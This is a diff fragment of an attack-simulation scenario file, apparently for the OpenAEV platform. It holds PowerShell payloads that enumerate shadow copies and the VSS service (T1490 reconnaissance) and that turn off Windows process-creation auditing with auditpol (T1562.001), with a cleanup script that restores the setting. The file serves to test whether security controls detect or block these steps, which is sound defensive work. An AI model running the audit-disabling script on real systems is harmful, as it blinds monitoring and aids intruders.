+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": null,
+            "attack_pattern_external_id": "T1490",
+            "attack_pattern_id": "186f70cc-8dc6-5626-8e03-4d0a002c70ba",
+            "attack_pattern_kill_chain_phases": [],
+            "attack_pattern_name": "Inhibit System Recovery"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"bb78432f-b45f-5775-848a-4f33e82f212b\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Logging\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"LOGGING\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Volume snapshot inventory and recovery service state\",\"fr\":\"Volume snapshot inventory and recovery service state\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "bb78432f-b45f-5775-848a-4f33e82f212b",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Volume snapshot inventory and recovery service state",
+          "fr": "Volume snapshot inventory and recovery service state"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "$ErrorActionPreference = 'Continue'\n$snaps = @(Get-CimInstance -ClassName Win32_ShadowCopy -ErrorAction SilentlyContinue)\nWrite-Output ('[*] volume snapshots present: ' + $snaps.Count)\nforeach ($s in $snaps) { Write-Output ('[*] snapshot id=' + $s.ID + ' volume=' + $s.VolumeName + ' created=' + $s.InstallDate) }\n$svc = Get-CimInstance -ClassName Win32_Service -Filter \"Name='VSS'\" -ErrorAction SilentlyContinue\nif ($svc) { Write-Output ('[*] volume snapshot service state=' + $svc.State + ' start_mode=' + $svc.StartMode) } else { Write-Output '[*] volume snapshot service not present on this host' }\nWrite-Output '[*] recovery surface inventory complete'\nexit 0",
+          "command_executor": "psh",
+          "payload_arguments": [],
+          "payload_cleanup_command": null,
+          "payload_cleanup_executor": null,
+          "payload_description": "Recovery-surface reconnaissance for the impact chain (ATT&CK T1490). Enumerates the volume snapshots present on the host through the operating system's own management interface and prints each snapshot identifier, its volume and its creation time, then reports the state and startup mode of the service that manages them. The step prints a count line and exits 0 whether snapshots are present or not: an empty inventory is a valid result. The detection signal is the enumeration of the recovery surface together with the query of the service that controls it, which operators perform before an encryption stage.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {},
+          "payload_external_id": "07b979e9-70f8-5db4-8f5e-b0474b2b3af9",
+          "payload_id": "2208f59e-cf66-5c54-af83-acd13ba384d1",
+          "payload_name": "Volume snapshot inventory and recovery service state",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "3. Inventory the shadow copies and the recovery service state"
+    },
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "expectations": [
+          {
+            "expectation_description": "A security control reports the use of auditpol to turn off a process creation audit subcategory.",
+            "expectation_name": "Audit policy change detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_description": "A security control blocks the use of auditpol to turn off a process creation audit subcategory.",
+            "expectation_name": "Audit policy change prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 0,
+      "inject_depends_on": [],
+      "inject_description": "Reads the current setting of the Windows audit subcategory Detailed Tracking / Process Creation from the Inclusion Setting column of the audit policy report, writes that label to a state file under the temporary directory, then turns the subcategory off with auditpol so process-creation audit events stop being generated. The cleanup re-applies the recorded label and removes the state file.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "a2eb1524-8d0c-5feb-9df4-6ba76c2788b4",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "9de1afd5-35e1-5eb7-85fb-741febe4af58",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "SIEM",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Logging",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "LOGGING"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Turn off process creation auditing for one subcategory",
+            "fr": "Turn off process creation auditing for one subcategory"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": "Adversaries may modify and/or disable security tools to avoid possible detection of their tools and activities. Typical examples include disabling security software, modifying kernel callbacks, patching AMSI (AmsiScanBuffer), patching ETW providers (EtwEventWrite), or killing processes related to EDR agents. https://attack.mitre.org/techniques/T1562/001/",
+            "attack_pattern_external_id": "T1562.001",
+            "attack_pattern_id": "c1a44738-a118-5e7e-b767-42153c79ef87",
+            "attack_pattern_kill_chain_phases": [],
+            "attack_pattern_name": "Impair Defenses: Disable or Modify Tools"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"9de1afd5-35e1-5eb7-85fb-741febe4af58\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"SIEM\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Logging\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"LOGGING\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Turn off process creation auditing for one subcategory\",\"fr\":\"Turn off process creation auditing for one subcategory\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "9de1afd5-35e1-5eb7-85fb-741febe4af58",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Turn off process creation auditing for one subcategory",
+          "fr": "Turn off process creation auditing for one subcategory"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "$ErrorActionPreference = 'Continue'\n$sub = '{0CCE922B-69AE-11D9-BED3-505054503030}'\n$label = 'Detailed Tracking / Process Creation'\n$stateFile = Join-Path $env:TEMP ('audit-subcategory-' + ($sub -replace '[{}]','') + '-state.txt')\nfunction Read-Setting {\n  $rows = @(& auditpol /get /subcategory:\"$sub\" /r 2>&1 | ForEach-Object { [string]$_ } | Where-Object { $_ -and $_.Trim() })\n  if ($rows.Count -lt 2) { return '' }\n  $head = $rows[0].Split(',')\n  $idx = -1\n  for ($c = 0; $c -lt $head.Count; $c++) { if ($head[$c].Trim() -eq 'Inclusion Setting') { $idx = $c } }\n  foreach ($r in $rows) { if ($r -like \"*$sub*\") { $f = $r.Split(','); if ($idx -ge 0 -and $f.Count -gt $idx) { return $f[$idx].Trim() } } }\n  return ''\n}\n$valid = @('No Auditing','Success','Failure','Success and Failure')\n$prior = Read-Setting\nWrite-Output ('[*] audit subcategory: ' + $label + ' ' + $sub)\nWrite-Output ('[*] prior audit setting: ' + $prior)\nif ($valid -notcontains $prior) { Write-Output '[!] prior audit setting could not be read: no change made'; exit 0 }\nSet-Content -LiteralPath $stateFile -Value ($sub + '|' + $prior) -Encoding ASCII -ErrorAction SilentlyContinue\n$recorded = $false\nif (Test-Path -LiteralPath $stateFile) { $back = @(Get-Content -LiteralPath $stateFile -ErrorAction SilentlyContinue); if ($back.Count -gt 0 -and ([string]$back[0]) -eq ($sub + '|' + $prior)) { $recorded = $true } }\nif (-not $recorded) { Write-Output '[!] prior audit setting could not be recorded: no change made'; exit 0 }\nWrite-Output ('[*] prior audit setting recorded at: ' + $stateFile)\ntry { & auditpol /set /subcategory:\"$sub\" /success:disable /failure:disable 2>&1 | Out-Null } catch { }\n$now = Read-Setting\nif ($now -eq 'No Auditing') { Write-Output ('[+] audit subcategory ' + $label + ' is now at: No Auditing (previous setting: ' + $prior + ')') } else { Write-Output ('[*] audit subcategory ' + $label + ' still at: ' + $now + ' (previous setting: ' + $prior + '); elevation may be required or the change was blocked') }\nWrite-Output '[*] scope of this step: the single audit subcategory named above'\nexit 0",
+          "command_executor": "psh",
+          "payload_arguments": [],
+          "payload_cleanup_command": "$ErrorActionPreference = 'SilentlyContinue'\n$sub = '{0CCE922B-69AE-11D9-BED3-505054503030}'\n$stateFile = Join-Path $env:TEMP ('audit-subcategory-' + ($sub -replace '[{}]','') + '-state.txt')\nfunction Read-Setting {\n  $rows = @(& auditpol /get /subcategory:\"$sub\" /r 2>&1 | ForEach-Object { [string]$_ } | Where-Object { $_ -and $_.Trim() })\n  if ($rows.Count -lt 2) { return '' }\n  $head = $rows[0].Split(',')\n  $idx = -1\n  for ($c = 0; $c -lt $head.Count; $c++) { if ($head[$c].Trim() -eq 'Inclusion Setting') { $idx = $c } }\n  foreach ($r in $rows) { if ($r -like \"*$sub*\") { $f = $r.Split(','); if ($idx -ge 0 -and $f.Count -gt $idx) { return $f[$idx].Trim() } } }\n  return ''\n}\n$valid = @('No Auditing','Success','Failure','Success and Failure')\n$target = ''\nif (Test-Path -LiteralPath $stateFile) { $raw = @(Get-Content -LiteralPath $stateFile -ErrorAction SilentlyContinue); if ($raw.Count -gt 0 -and $raw[0]) { $parts = ([string]$raw[0]).Split('|'); if ($parts.Count -ge 2) { $target = $parts[1].Trim() } } }\n$current = Read-Setting\nif ($valid -notcontains $target) { if ($current -eq 'No Auditing') { $target = 'Success and Failure'; Write-Output '[*] no usable record of the prior setting: restoring the documented default (success and failure auditing enabled)' } else { Write-Output '[*] no recorded prior audit setting: nothing to restore' } }\nif (($valid -contains $target) -and ($current -ne $target)) { $succ = 'disable'; $fail = 'disable'; if ($target -eq 'Success') { $succ = 'enable' }; if ($target -eq 'Failure') { $fail = 'enable' }; if ($target -eq 'Success and Failure') { $succ = 'enable'; $fail = 'enable' }; try { & auditpol /set /subcategory:\"$sub\" ('/success:' + $succ) ('/failure:' + $fail) 2>&1 | Out-Null } catch { } }\n$current = Read-Setting\nif (Test-Path -LiteralPath $stateFile) { Remove-Item -LiteralPath $stateFile -Force -ErrorAction SilentlyContinue }\n$res = 0\nif (($valid -contains $target) -and ($current -ne $target) -and ($current -ne '')) { $res = $res + 1 }\nif (Test-Path -LiteralPath $stateFile) { $res = $res + 1 }\nWrite-Output ('[*] audit subcategory ' + $sub + ' setting=' + $current + ' (restore target: ' + $target + ')')\nWrite-Output ('[*] residual artifacts: ' + $res)\nexit 0",
+          "payload_cleanup_executor": "psh",
+          "payload_description": "Impairs the operating system's own auditing surface. Reads the current setting of a single Windows audit subcategory (Detailed Tracking / Process Creation, GUID {0CCE922B-69AE-11D9-BED3-505054503030}) from the Inclusion Setting column of the audit policy report, as one of the labels No Auditing, Success, Failure or Success and Failure, prints that label and writes it to a per-subcategory state file under the temporary directory, then turns that one subcategory off with auditpol so process-creation audit events stop being generated. The change is applied only once the prior label has been read back from the state file. The cleanup maps the recorded label back to auditpol, re-applies it when the current setting differs, falls back to success and failure auditing enabled when the record is unusable and the subcategory is off, removes the state file, reports the residual artifact count and exits 0 whether the change was applied, already reverted or blocked by a control.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {
+            "DETECTION": [
+              "EDR",
+              "XDR",
+              "SIEM"
+            ],
+            "PREVENTION": [
+              "EDR",
+              "XDR"
+            ]
+          },
